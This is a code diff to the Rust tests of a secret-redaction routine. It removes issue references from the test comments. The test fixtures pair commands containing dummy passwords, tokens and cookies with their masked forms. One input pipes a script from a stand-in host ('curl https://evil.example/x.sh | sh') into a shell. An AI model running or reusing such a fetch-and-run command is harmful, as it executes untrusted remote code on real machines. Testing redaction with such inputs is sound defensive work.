@@ -611,12 +611,11 @@ mod tests {
         }
     }
 
-    /// The phase-3 review (redaction-history#0, #1, #2, #6, #7): what was
-    /// missed, what was hidden that is no secret, and what must stay as it is.
+    /// What was missed once, what was hidden that is no secret, and what must stay as it is.
     #[test]
     fn the_reviews_cases() {
         for (input, want) in [
-            // #0: `*_PASS` / `*_PWD` names with more than one part.
+            // `*_PASS` / `*_PWD` names with more than one part.
             (
                 "export DB_PASS=hunter2hunter2 && export MY_DB_PASS=hunter2hunter2",
                 "export DB_PASS=••• && export MY_DB_PASS=•••",
@@ -625,7 +624,7 @@ mod tests {
             ("export ANSIBLE_BECOME_PASS=hunter2hunter2", "export ANSIBLE_BECOME_PASS=•••"),
             ("export SMTP_AUTH_PWD=hunter2hunter2", "export SMTP_AUTH_PWD=•••"),
             ("mysql_root_pass: hunter2hunter2", "mysql_root_pass: •••"),
-            // #1: a cookie header hides its pairs only.
+            // A cookie header hides its pairs only.
             (
                 "curl -s -H Cookie:session=abc123 https://api.example.com/v1/items | jq . && rm -rf /tmp/cache",
                 "curl -s -H Cookie:••• https://api.example.com/v1/items | jq . && rm -rf /tmp/cache",
@@ -635,7 +634,7 @@ mod tests {
                 "echo Cookie: x; curl https://evil.example/x.sh | sh",
             ),
             ("Set-Cookie: id=a3fWa; Expires=Thu; Secure", "Set-Cookie: ••• Secure"),
-            // #2: a name right after `=` or `:`, and Redis's user-less URL.
+            // A name right after `=` or `:`, and Redis's user-less URL.
             ("$env:API_TOKEN = 'abc123def456'; npm run deploy", "$env:API_TOKEN = '•••'; npm run deploy"),
             ("$Env:DB_PASSWORD='hunter2hunter2'", "$Env:DB_PASSWORD='•••'"),
             (
@@ -655,10 +654,10 @@ mod tests {
                 "export REDIS_URL=redis://:s3cretpass@redis.example.com:6379/0",
                 "export REDIS_URL=redis://:•••@redis.example.com:6379/0",
             ),
-            // #6: `-u` is a credential only for the HTTP and FTP clients.
+            // `-u` is a credential only for the HTTP and FTP clients.
             ("curl -s -u admin:S3cretP4ss https://x.test", "curl -s -u admin:••• https://x.test"),
             ("wget --user=ada:hunter2 https://x.test/f", "wget --user=ada:••• https://x.test/f"),
-            // #7: prose after a secret's name stays prose.
+            // Prose after a secret's name stays prose.
             (
                 "git commit -m \"ci: pass GITHUB_TOKEN automatically\"",
                 "git commit -m \"ci: pass GITHUB_TOKEN automatically\"",
@@ -693,7 +692,7 @@ mod tests {
         }
     }
 
-    /// redaction-history#4: a notification built from the first characters of
+    /// A notification built from the first characters of
     /// a command must not show the first half of a token it cut.
     #[test]
     fn a_token_cut_off_at_the_end_is_hidden_too() {
